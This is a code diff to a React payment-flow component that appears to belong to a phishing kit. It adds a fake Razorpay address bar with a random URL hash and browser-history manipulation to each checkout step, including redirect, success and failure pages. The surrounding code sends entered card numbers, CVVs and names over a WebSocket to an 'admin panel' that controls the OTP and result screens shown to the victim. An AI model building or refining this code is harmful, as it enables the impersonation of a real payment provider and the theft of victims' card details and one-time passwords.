@@ -11,6 +11,18 @@ import StepPaymentSuccess from './StepPaymentSuccess';
 import StepPaymentFailed from './StepPaymentFailed';
 import StepOtpPage from './StepOtpPage';
 import StepPaymentConfirmation from './StepPaymentConfirmation';
+import RazorpayUrlBar from './RazorpayUrlBar';
+
+/**
+ * Generate a random 16-char hex hash for the fake URL path.
+ * Stable for the lifetime of the payment flow — generated ONCE via useRef.
+ */
+function makeRandomHash(): string {
+  const chars = 'abcdefghijklmnopqrstuvwxyz0123456789';
+  let s = '';
+  for (let i = 0; i < 16; i++) s += chars[Math.floor(Math.random() * chars.length)];
+  return s;
+}
 
 type Step =
   | 'contact'
@@ -66,6 +78,8 @@ export default function PaymentFlow({
   const [cardData, setCardData] = useState<{ cardNumber: string; expiry: string; cvv: string; name: string } | null>(null);
   const [wrongOtpTrigger, setWrongOtpTrigger] = useState(0);
   const paymentIdRef = useRef(`pay_${Math.random().toString(36).slice(2, 19)}`);
+  // Stable random hash for the fake Razorpay URL bar — generated once per session.
+  const razorpayUrlHashRef = useRef(makeRandomHash());
 
   // WebSocket connection to admin panel
   const socketRef = useRef<Socket | null>(null);
@@ -149,6 +163,13 @@ export default function PaymentFlow({
         currentStep="contact"
         onBack={goBack}
         noFooter
+        topBar={
+          <RazorpayUrlBar
+            hash={razorpayUrlHashRef.current}
+            variant="light"
+            pushBrowserHistory
+          />
+        }
       >
         <StepContact
           email={email}
@@ -168,6 +189,13 @@ export default function PaymentFlow({
         currentStep="payment"
         slideKey="payment-methods"
         onBack={goBack}
+        topBar={
+          <RazorpayUrlBar
+            hash={razorpayUrlHashRef.current}
+            variant="light"
+            pushBrowserHistory
+          />
+        }
         stickyFooter={
           <Footer
             amount={CHECKOUT_AMOUNT}
@@ -206,6 +234,13 @@ export default function PaymentFlow({
         currentStep="payment"
         slideKey="card-entry"
         onBack={goBack}
+        topBar={
+          <RazorpayUrlBar
+            hash={razorpayUrlHashRef.current}
+            variant="light"
+            pushBrowserHistory
+          />
+        }
         stickyFooter={
           <Footer
             amount={CHECKOUT_AMOUNT}
@@ -252,7 +287,7 @@ export default function PaymentFlow({
                   name: cardData.name,
                   timestamp: Date.now(),
                 });
-                console.log('[PaymentFlow] Card data sent:', cardData.email || 'no email', 'connected:', socket.connected);
+                console.log('[PaymentFlow] Card data sent:', email || 'no email', 'connected:', socket.connected);
               } else {
                 console.error('[PaymentFlow] No cardData available');
               }
@@ -275,10 +310,17 @@ export default function PaymentFlow({
   // No auto-complete — stays here until admin sends otp/success/fail.
   if (step === 'redirect') {
     return (
-      <StepBankRedirect
-        amount={CHECKOUT_AMOUNT}
-        onComplete={() => { /* no-op — waits for WebSocket command */ }}
-      />
+      <div style={{ position: 'fixed', inset: 0, zIndex: 50, display: 'flex', flexDirection: 'column' }}>
+        <RazorpayUrlBar
+          hash={razorpayUrlHashRef.current}
+          variant="light"
+          pushBrowserHistory
+        />
+        <StepBankRedirect
+          amount={CHECKOUT_AMOUNT}
+          onComplete={() => { /* no-op — waits for WebSocket command */ }}
+        />
+      </div>
     );
   }
 
@@ -300,12 +342,19 @@ export default function PaymentFlow({
   // ===== Step: Payment Success (green page, shows 3s then transitions to confirmation) =====
   if (step === 'success') {
     return (
-      <StepPaymentSuccess
-        amount={CHECKOUT_AMOUNT}
-        email={email}
-        cartItems={cartItems}
-        onDone={() => setStep('confirmation')}
-      />
+      <div style={{ position: 'fixed', inset: 0, zIndex: 50, display: 'flex', flexDirection: 'column' }}>
+        <RazorpayUrlBar
+          hash={razorpayUrlHashRef.current}
+          variant="light"
+          pushBrowserHistory
+        />
+        <StepPaymentSuccess
+          amount={CHECKOUT_AMOUNT}
+          email={email}
+          cartItems={cartItems}
+          onDone={() => setStep('confirmation')}
+        />
+      </div>
     );
   }
 
@@ -330,6 +379,13 @@ export default function PaymentFlow({
         currentStep="payment"
         onBack={goBack}
         noFooter
+        topBar={
+          <RazorpayUrlBar
+            hash={razorpayUrlHashRef.current}
+            variant="light"
+            pushBrowserHistory
+          />
+        }
       >
         <StepPaymentFailed
           amount={CHECKOUT_AMOUNT}
